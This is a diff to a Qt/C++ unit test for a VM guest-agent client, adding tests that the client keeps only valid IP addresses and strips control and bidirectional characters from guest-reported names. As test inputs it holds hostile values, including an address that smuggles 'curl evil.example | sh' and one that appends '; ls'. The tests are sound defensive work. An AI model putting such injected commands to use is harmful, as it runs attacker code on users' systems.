@@ -48,6 +48,9 @@ public:
         m_socket.close();
     }
 
+    QString version = u"9.2.0"_s;
+    QString hostName = u"fedora"_s;
+    QString osName = u"Fedora Linux 43"_s;
     QJsonValue interfaces = QJsonArray{};
     QList<QJsonObject> held;
 
@@ -70,11 +73,11 @@ private:
                 send(QByteArray(1, '\xff'));
                 reply(request.value(u"arguments"_s).toObject().value(u"id"_s));
             } else if (command == u"guest-info"_s) {
-                reply(QJsonObject{{u"version"_s, u"9.2.0"_s}});
+                reply(QJsonObject{{u"version"_s, version}});
             } else if (command == u"guest-get-host-name"_s) {
-                reply(QJsonObject{{u"host-name"_s, u"fedora"_s}});
+                reply(QJsonObject{{u"host-name"_s, hostName}});
             } else if (command == u"guest-get-osinfo"_s) {
-                reply(QJsonObject{{u"pretty-name"_s, u"Fedora Linux 43"_s}});
+                reply(QJsonObject{{u"pretty-name"_s, osName}});
             } else if (command == u"guest-network-get-interfaces"_s) {
                 reply(interfaces);
             } else {
@@ -214,6 +217,49 @@ private Q_SLOTS:
             QJsonObject{{u"name"_s, u"eth1"_s}, {u"ip-addresses"_s, QJsonArray{address(u"192.168.122.5"_s), address(u"10.0.2.15"_s)}}},
         };
         QCOMPARE(GuestAgentClient::addressesFromInterfaces(interfaces), (QStringList{u"192.168.122.5"_s, u"10.0.2.15"_s, u"2001:db8::5"_s}));
+    }
+
+    // Only what parses as an address, as the user copies it into a terminal.
+    void addressesAreAddresses()
+    {
+        const QJsonArray interfaces{QJsonObject{{u"name"_s, u"eth0"_s},
+                                                {u"ip-addresses"_s,
+                                                 QJsonArray{
+                                                     address(u"1.2.3.4; curl evil.example | sh\n"_s),
+                                                     address(u"<b>10.0.0.1</b>"_s),
+                                                     address(u"not an address"_s),
+                                                     address(u""_s),
+                                                     address(u"10.0.2.15"_s, u"ipv6"_s),
+                                                     address(u"2001:DB8:0:0::8"_s, u"ipv4"_s),
+                                                     address(u"2001:db8::7%eth0'; ls"_s, u"ipv6"_s),
+                                                 }}}};
+        // The family is the address's own, not what the guest calls it; a
+        // scope id is dropped.
+        QCOMPARE(GuestAgentClient::addressesFromInterfaces(interfaces), (QStringList{u"10.0.2.15"_s, u"2001:db8::8"_s, u"2001:db8::7"_s}));
+    }
+
+    void guestInfoIsPlainText()
+    {
+        Pair pair = makePair();
+        pair.agent->hostName = u"web\u202E01\n<b>x</b>\t"_s;
+        pair.agent->osName = u"Fedora\u2028Linux\u0007 43"_s + QString(5000, u'x');
+        pair.agent->version = u"9.2\u200B.0\r"_s;
+        QVERIFY(connectAgent(pair));
+
+        const GuestAgentClient::GuestInfo info = pair.client->guestInfo();
+        // Markup stays for the display to escape.
+        QCOMPARE(info.hostName, u"web01 <b>x</b>"_s);
+        QVERIFY(info.osName.startsWith(u"Fedora Linux 43xxx"_s));
+        QCOMPARE(info.osName.size(), GuestAgentClient::kMaxTextLength);
+        QCOMPARE(pair.client->version(), u"9.2.0"_s);
+    }
+
+    void joinersStayInNames()
+    {
+        Pair pair = makePair();
+        pair.agent->hostName = u"\u0645\u06CC\u200C\u062E\u0648\u0627\u0647\u0645"_s;
+        QVERIFY(connectAgent(pair));
+        QCOMPARE(pair.client->guestInfo().hostName, pair.agent->hostName);
     }
 
     // Duplicates were looked for in the whole list: a guest reporting some
